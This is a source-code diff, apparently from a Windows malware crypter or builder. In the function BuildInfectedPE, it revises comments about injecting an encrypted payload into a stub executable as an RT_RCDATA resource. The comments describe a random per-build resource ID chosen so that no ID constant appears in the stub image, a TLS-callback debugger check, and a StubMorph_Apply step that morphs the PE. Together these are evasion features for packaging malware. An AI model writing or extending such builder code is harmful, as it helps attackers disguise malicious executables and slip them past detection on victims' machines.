@@ -63,11 +63,12 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
     }
 
     // 2. --disable tls is a metadata flag now; the TLS callback always runs and
-    //    only records detection (g_TlsDebugDetected).  No stub patching.
+    //    only records detection (g_TlsDebugDetected).  This phase does not patch
+    //    the TLS guard; StubMorph_Apply below still morphs the PE.
 
     // 2b. Per-build RT_RCDATA ID.  No marker patching: the Stub enumerates
-    //     RT_RCDATA entries and takes the only one, so no resource ID constant
-    //     exists in the stub image.
+    //     RT_RCDATA entries and takes the first numeric one, so no resource ID
+    //     constant exists in the stub image.  A valid build contains exactly one.
     WORD  resourceId = 101;
     {
         BYTE rnd[2] = { 0 };
@@ -116,7 +117,7 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
     printf("[*] Beginning Resource Update for .rsrc injection...\n");
     printf("[*] v2 resource: %lu bytes (records + AEAD footer)\n", totalResourceSize);
 
-    // 2. Open Resource Editor
+    // 4. Open Resource Editor
     HANDLE hUpdate = BeginUpdateResourceA(outputPath, FALSE);
     if (!hUpdate) {
         printf("[!] Failed to open executable for Resource updates. Error: %lu\n", GetLastError());
@@ -125,7 +126,7 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
         return FALSE;
     }
 
-    // 3. Inject the payload as RT_RCDATA under the per-build integer ID
+    // 5. Inject the payload as RT_RCDATA under the per-build integer ID
     printf("[*] Committing %lu bytes into RT_RCDATA ID %u...\n", totalResourceSize, resourceId);
     /* (LPCSTR) cast: CharacterSet=Unicode makes RT_* expand to LPWSTR; *A APIs want LPCSTR.
      * MAKEINTRESOURCE values are integer IDs in pointer form — safe either width. */
@@ -139,7 +140,7 @@ BOOL BuildInfectedPE(const char* stubPath, const char* outputPath,
         return FALSE;
     }
 
-    // 4. Save file
+    // 6. Save file
     if (!EndUpdateResourceA(hUpdate, FALSE)) {
         printf("[!] Failed to save updated executable. Error: %lu\n", GetLastError());
         HeapFree(GetProcessHeap(), 0, resPayload);
